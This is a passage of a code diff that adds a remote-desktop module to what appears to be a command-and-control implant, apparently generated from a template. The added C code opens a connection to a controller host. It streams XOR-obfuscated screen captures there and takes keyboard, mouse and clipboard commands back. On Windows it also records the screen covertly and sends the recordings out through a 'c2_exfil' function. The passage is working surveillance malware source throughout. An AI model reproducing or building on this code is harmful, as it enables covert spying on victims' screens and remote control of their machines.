+    if (strcmp(arg, "refresh") == 0) {
+        rd_reset_frame();
+        return;
+    }
+#ifndef _WIN32
+    /* clipboard */
+    if (strcmp(arg, "clip:get") == 0) {
+        rd_clip_get();
+        return;
+    }
+    if (strncmp(arg, "clip:set:", 9) == 0) {
+        rd_clip_set(arg + 9);
+        return;
+    }
+    /* multi-monitor */
+    if (strcmp(arg, "monitors") == 0) {
+        rd_list_monitors();
+        return;
+    }
+    if (strncmp(arg, "monitor:", 8) == 0) {
+        g_rd_monitor = atoi(arg + 8);
+        char msg[32];
+        snprintf(msg, sizeof(msg), "monitor=%d", g_rd_monitor);
+        c2_exfil("RD", msg, (int)strlen(msg));
+        return;
+    }
+    /* reset monitor to all-screens */
+    if (strcmp(arg, "monitor:all") == 0) {
+        g_rd_monitor = -1;
+        c2_exfil("RD", "monitor=all", 11);
+        return;
+    }
+    /* force input backend re-detect */
+    if (strcmp(arg, "input:reset") == 0) {
+        xt_cleanup(); ui_cleanup();
+        g_input_tool = -1;
+        detect_input_tool();
+        char msg[32];
+        snprintf(msg, sizeof(msg), "input=%d", g_input_tool);
+        c2_exfil("RD", msg, (int)strlen(msg));
+        return;
+    }
+    /* force specific input backend */
+    if (strncmp(arg, "input:", 6) == 0) {
+        const char *be = arg + 6;
+        xt_cleanup(); ui_cleanup();
+        if (strcmp(be, "xtest")  == 0 && xt_init() == 0)     g_input_tool = INPUT_XTEST;
+        else if (strcmp(be, "uinput") == 0 && (g_ui_fd = ui_init()) >= 0) g_input_tool = INPUT_UINPUT;
+        else if (strcmp(be, "ydotool") == 0) g_input_tool = INPUT_YDOTOOL;
+        else if (strcmp(be, "xdotool") == 0) g_input_tool = INPUT_XDOTOOL;
+        else g_input_tool = INPUT_NONE;
+        char msg[32]; snprintf(msg, sizeof(msg), "input=%d", g_input_tool);
+        c2_exfil("RD", msg, (int)strlen(msg));
+        return;
+    }
+#endif
+}
+
+#ifndef HTTP_TRANSPORT
+
+static int rd_send_all(
+#ifdef _WIN32
+    SOCKET sock,
+#else
+    int sock,
+#endif
+    const void *data, int len)
+{
+    int sent = 0;
+    while (sent < len) {
+        int n;
+#ifdef _WIN32
+        n = send(sock, (const char *)data + sent, len - sent, 0);
+#else
+        n = (int)send(sock, (const char *)data + sent, len - sent, MSG_NOSIGNAL);
+#endif
+        if (n <= 0) return -1;
+        sent += n;
+    }
+    return 0;
+}
+
+#ifdef _WIN32
+
+static DWORD WINAPI rd_stream_thread(LPVOID param) {
+    (void)param;
+    unsigned int _xs = 0, _xr = 0;
+
+    SOCKET sock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (sock == INVALID_SOCKET) { rd_streaming = 0; return 1; }
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons(RD_PORT);
+    sa.sin_addr.s_addr = inet_addr(g_rd_host);
+
+    if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        closesocket(sock); rd_streaming = 0; return 1;
+    }
+
+{% if config.transport_key is defined and config.transport_key %}
+    send(sock, (const char *)_rd_xor_key, 4, 0);
+{% endif %}
+
+    {
+        unsigned char magic[8] = {'G','R','V','K','D','E','S','K'};
+        rd_xor(magic, 8, &_xs);
+        send(sock, (const char *)magic, 8, 0);
+    }
+
+    char inbuf[2048];
+    int inbuf_len = 0;
+
+    while (rd_streaming) {
+        unsigned char *frame_data = NULL;
+        int frame_len = 0;
+        int rc = rd_capture(&frame_data, &frame_len);
+
+        if (rc > 0 && frame_data && frame_len > 0) {
+            unsigned char hdr[4];
+            hdr[0] = (frame_len >> 24) & 0xFF;
+            hdr[1] = (frame_len >> 16) & 0xFF;
+            hdr[2] = (frame_len >> 8) & 0xFF;
+            hdr[3] = frame_len & 0xFF;
+            rd_xor(hdr, 4, &_xs);
+            if (rd_send_all(sock, hdr, 4) != 0) break;
+            rd_xor(frame_data, frame_len, &_xs);
+            if (rd_send_all(sock, frame_data, frame_len) != 0) break;
+        }
+
+        {
+            u_long nb = 1;
+            ioctlsocket(sock, FIONBIO, &nb);
+            int n = recv(sock, inbuf + inbuf_len, (int)(sizeof(inbuf) - inbuf_len - 1), 0);
+            nb = 0;
+            ioctlsocket(sock, FIONBIO, &nb);
+
+            if (n > 0) {
+                rd_xor((unsigned char *)(inbuf + inbuf_len), n, &_xr);
+                inbuf_len += n;
+                inbuf[inbuf_len] = '\0';
+                char *line = inbuf;
+                while (1) {
+                    char *nl = strchr(line, '\n');
+                    if (!nl) break;
+                    *nl = '\0';
+                    if (line[0]) rd_parse_input(line);
+                    line = nl + 1;
+                }
+                int rem = inbuf_len - (int)(line - inbuf);
+                if (rem > 0) memmove(inbuf, line, rem);
+                inbuf_len = rem;
+            } else if (n == 0) {
+                break;
+            }
+        }
+
+        Sleep(rc > 0 ? rd_interval : 50);
+    }
+
+    closesocket(sock);
+    rd_streaming = 0;
+    return 0;
+}
+
+#else
+
+static void *rd_stream_thread(void *param) {
+    (void)param;
+    unsigned int _xs = 0, _xr = 0;
+
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock < 0) { rd_streaming = 0; return NULL; }
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons(RD_PORT);
+    sa.sin_addr.s_addr = inet_addr(g_rd_host);
+
+    if (connect(sock, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        close(sock); rd_streaming = 0; return NULL;
+    }
+
+{% if config.transport_key is defined and config.transport_key %}
+    send(sock, (const char *)_rd_xor_key, 4, MSG_NOSIGNAL);
+{% endif %}
+
+    {
+        unsigned char magic[8] = {'G','R','V','K','D','E','S','K'};
+        rd_xor(magic, 8, &_xs);
+        send(sock, (const char *)magic, 8, MSG_NOSIGNAL);
+    }
+
+    char inbuf[2048];
+    int inbuf_len = 0;
+
+    while (rd_streaming) {
+        unsigned char *frame_data = NULL;
+        int frame_len = 0;
+        int rc = rd_capture(&frame_data, &frame_len);
+
+        if (rc > 0 && frame_data && frame_len > 0) {
+            unsigned char hdr[4];
+            hdr[0] = (frame_len >> 24) & 0xFF;
+            hdr[1] = (frame_len >> 16) & 0xFF;
+            hdr[2] = (frame_len >> 8) & 0xFF;
+            hdr[3] = frame_len & 0xFF;
+            rd_xor(hdr, 4, &_xs);
+            if (rd_send_all(sock, hdr, 4) != 0) break;
+            rd_xor(frame_data, frame_len, &_xs);
+            if (rd_send_all(sock, frame_data, frame_len) != 0) break;
+        }
+
+        {
+            int flags = fcntl(sock, F_GETFL, 0);
+            fcntl(sock, F_SETFL, flags | O_NONBLOCK);
+            int n = (int)recv(sock, inbuf + inbuf_len, sizeof(inbuf) - inbuf_len - 1, 0);
+            fcntl(sock, F_SETFL, flags);
+
+            if (n > 0) {
+                rd_xor((unsigned char *)(inbuf + inbuf_len), n, &_xr);
+                inbuf_len += n;
+                inbuf[inbuf_len] = '\0';
+                char *line = inbuf;
+                while (1) {
+                    char *nl = strchr(line, '\n');
+                    if (!nl) break;
+                    *nl = '\0';
+                    if (line[0]) rd_parse_input(line);
+                    line = nl + 1;
+                }
+                int rem = inbuf_len - (int)(line - inbuf);
+                if (rem > 0) memmove(inbuf, line, rem);
+                inbuf_len = rem;
+            } else if (n == 0) {
+                break;
+            }
+        }
+
+        usleep((rc > 0 ? rd_interval : 50) * 1000);
+    }
+
+    close(sock);
+    rd_streaming = 0;
+    return NULL;
+}
+
+#endif
+#endif
+
+#ifdef HTTP_TRANSPORT
+
+static void rd_dispatch_input(const char *buf, int len) {
+    if (len <= 0) return;
+    char tmp[4096];
+    if (len >= (int)sizeof(tmp)) len = (int)sizeof(tmp) - 1;
+    memcpy(tmp, buf, len);
+    tmp[len] = '\0';
+    char *line = tmp;
+    while (1) {
+        char *nl = strchr(line, '\n');
+        if (nl) *nl = '\0';
+        if (line[0]) rd_parse_input(line);
+        if (!nl) break;
+        line = nl + 1;
+    }
+}
+
+static void rd_http_loop(void) {
+    int idle_count = 0;
+    while (rd_streaming) {
+        unsigned char *frame_data = NULL;
+        int frame_len = 0;
+        int rc = rd_capture(&frame_data, &frame_len);
+
+        char input_buf[4096];
+        int ilen = 0;
+
+        if (rc > 0 && frame_data && frame_len > 0) {
+            ilen = c2_rd_frame(frame_data, frame_len, input_buf, sizeof(input_buf));
+            idle_count = 0;
+        } else {
+            idle_count++;
+            if (idle_count % 5 == 0) {
+                ilen = c2_rd_frame(NULL, 0, input_buf, sizeof(input_buf));
+            }
+        }
+
+        rd_dispatch_input(input_buf, ilen);
+
+#ifdef _WIN32
+        Sleep(rc > 0 ? rd_interval : 50);
+#else
+        usleep((rc > 0 ? rd_interval : 50) * 1000);
+#endif
+    }
+}
+
+#ifdef _WIN32
+static DWORD WINAPI rd_http_thread(LPVOID param) {
+    (void)param;
+    rd_http_loop();
+    rd_streaming = 0;
+    return 0;
+}
+#else
+static void *rd_http_thread(void *param) {
+    (void)param;
+    rd_http_loop();
+    rd_streaming = 0;
+    return NULL;
+}
+#endif
+#endif
+
+int mod_remote_desktop_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+/* ── Screen Recording (MJPEG) ── */
+
+#ifdef _WIN32
+static volatile int rd_recording = 0;
+static int rd_rec_interval = 1000;
+static int rd_rec_chunk_secs = {{ mod.rec_chunk_secs | default(30) }};
+
+static unsigned char *rd_rec_buf = NULL;
+static int rd_rec_buf_cap = 0;
+static int rd_rec_buf_pos = 0;
+static int rd_rec_frame_count = 0;
+static DWORD rd_rec_start_tick = 0;
+
+static void rd_rec_ensure(int extra) {
+    int need = rd_rec_buf_pos + extra;
+    if (need > rd_rec_buf_cap) {
+        rd_rec_buf_cap = need + need / 2 + 65536;
+        rd_rec_buf = (unsigned char *)realloc(rd_rec_buf, rd_rec_buf_cap);
+    }
+}
+
+static void rd_rec_flush_chunk(void) {
+    if (rd_rec_buf_pos <= 0 || !rd_rec_buf) return;
+    c2_exfil("SCREEN_REC", (const char *)rd_rec_buf, rd_rec_buf_pos);
+    rd_rec_buf_pos = 0;
+    rd_rec_frame_count = 0;
+    rd_rec_start_tick = GetTickCount();
+}
+
+static int rd_rec_capture_full(void) {
+    if (!gdiplus_init()) return -1;
+
+    int sw = GetSystemMetrics(SM_CXSCREEN);
+    int sh = GetSystemMetrics(SM_CYSCREEN);
+    int dw = (RD_SCALE >= 100) ? sw : sw * RD_SCALE / 100;
+    int dh = (RD_SCALE >= 100) ? sh : sh * RD_SCALE / 100;
+    if (dw < 1 || dh < 1) return -1;
+
+    HDC hScr = GetDC(NULL);
+    if (!hScr) return -1;
+
+    if (!g_cap_dc || g_cap_dw != dw || g_cap_dh != dh) {
+        if (g_cap_dc) DeleteDC(g_cap_dc);
+        if (g_cap_bmp) DeleteObject(g_cap_bmp);
+        g_cap_dc = CreateCompatibleDC(hScr);
+        g_cap_bmp = CreateCompatibleBitmap(hScr, dw, dh);
+        g_cap_dw = dw; g_cap_dh = dh;
+        SelectObject(g_cap_dc, g_cap_bmp);
+        if (RD_SCALE < 100) SetStretchBltMode(g_cap_dc, HALFTONE);
+    }
+
+    if (RD_SCALE >= 100)
+        BitBlt(g_cap_dc, 0, 0, dw, dh, hScr, 0, 0, SRCCOPY | CAPTUREBLT);
+    else
+        StretchBlt(g_cap_dc, 0, 0, dw, dh, hScr, 0, 0, sw, sh, SRCCOPY | CAPTUREBLT);
+    ReleaseDC(NULL, hScr);
+
+    int stride = dw * 4;
+    int px_need = stride * dh;
+    if (g_pixels_cap < px_need) {
+        g_pixels = (unsigned char *)realloc(g_pixels, px_need);
+        g_pixels_cap = px_need;
+    }
+    if (!g_pixels) return -1;
+
+    BITMAPINFOHEADER bmi;
+    memset(&bmi, 0, sizeof(bmi));
+    bmi.biSize = sizeof(bmi);
+    bmi.biWidth = dw;
+    bmi.biHeight = -dh;
+    bmi.biPlanes = 1;
+    bmi.biBitCount = 32;
+    bmi.biCompression = BI_RGB;
+    GetDIBits(g_cap_dc, g_cap_bmp, 0, dh, g_pixels, (BITMAPINFO *)&bmi, DIB_RGB_COLORS);
+
+    void *gpBmp = NULL;
+    if (fGdipBmpScan0(dw, dh, stride, 0x00022009, g_pixels, &gpBmp) != 0 || !gpBmp)
+        return -1;
+
+    int jpeg_sz = 0;
+    unsigned char *jpeg = encode_jpeg_mem(gpBmp, &jpeg_sz);
+    fGdipDisp(gpBmp);
+    if (!jpeg || jpeg_sz <= 0) return -1;
+
+    rd_rec_ensure(8 + jpeg_sz);
+    DWORD ts = GetTickCount() - rd_rec_start_tick;
+    rd_rec_buf[rd_rec_buf_pos++] = (ts >> 24) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = (ts >> 16) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = (ts >> 8) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = ts & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = (jpeg_sz >> 24) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = (jpeg_sz >> 16) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = (jpeg_sz >> 8) & 0xFF;
+    rd_rec_buf[rd_rec_buf_pos++] = jpeg_sz & 0xFF;
+    memcpy(rd_rec_buf + rd_rec_buf_pos, jpeg, jpeg_sz);
+    rd_rec_buf_pos += jpeg_sz;
+    free(jpeg);
+    rd_rec_frame_count++;
+
+    if ((GetTickCount() - rd_rec_start_tick) >= (DWORD)(rd_rec_chunk_secs * 1000))
+        rd_rec_flush_chunk();
+
+    return 0;
+}
+
+static DWORD WINAPI rd_rec_thread(LPVOID param) {
+    (void)param;
+    rd_rec_start_tick = GetTickCount();
+    rd_rec_buf_pos = 0;
+    rd_rec_frame_count = 0;
+    while (rd_recording) {
+        rd_rec_capture_full();
+        Sleep(rd_rec_interval);
+    }
+    if (rd_rec_buf_pos > 0) rd_rec_flush_chunk();
+    return 0;
+}
+#endif
+
+int mod_remote_desktop_trigger(const char *host, int port) {
+    (void)port;
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return 0;
+
+    if (strcmp(arg, "start") == 0 || strncmp(arg, "start:", 6) == 0) {
+        if (rd_streaming) return 0;
+
+        if (strncmp(arg, "start:", 6) == 0) {
+            rd_interval = atoi(arg + 6);
+            if (rd_interval < 1) rd_interval = 1;
+        } else {
+            rd_interval = 16;
+        }
+
+        strncpy(g_rd_host, host, sizeof(g_rd_host) - 1);
+        rd_streaming = 1;
+
+#ifdef HTTP_TRANSPORT
+#ifdef _WIN32
+        {
+            HANDLE t = CreateThread(NULL, 0, rd_http_thread, NULL, 0, NULL);
+            if (t) CloseHandle(t);
+        }
+#else
+        {
+            pthread_t t;
+            pthread_create(&t, NULL, rd_http_thread, NULL);
+            pthread_detach(t);
+        }
+#endif
+#else
+#ifdef _WIN32
+        {
+            HANDLE t = CreateThread(NULL, 0, rd_stream_thread, NULL, 0, NULL);
+            if (t) CloseHandle(t);
+        }
+#else
+        {
+            pthread_t t;
+            pthread_create(&t, NULL, rd_stream_thread, NULL);
+            pthread_detach(t);
+        }
+#endif
+#endif
+        return 0;
+    }
+
+    if (strcmp(arg, "stop") == 0) {
+        rd_streaming = 0;
+        return 0;
+    }
+
+#ifdef _WIN32
+    if (strcmp(arg, "record") == 0 || strncmp(arg, "record:", 7) == 0) {
+        if (rd_recording) return 0;
+        if (strncmp(arg, "record:", 7) == 0) {
+            rd_rec_interval = atoi(arg + 7);
+            if (rd_rec_interval < 100) rd_rec_interval = 100;
+        } else {
+            rd_rec_interval = 1000;
+        }
+        rd_recording = 1;
+        HANDLE t = CreateThread(NULL, 0, rd_rec_thread, NULL, 0, NULL);
+        if (t) CloseHandle(t);
+        return 0;
+    }
+
+    if (strcmp(arg, "record_stop") == 0) {
+        rd_recording = 0;
+        return 0;
+    }
+#endif
+
+    parse_and_dispatch(arg);
+    return 0;
+}
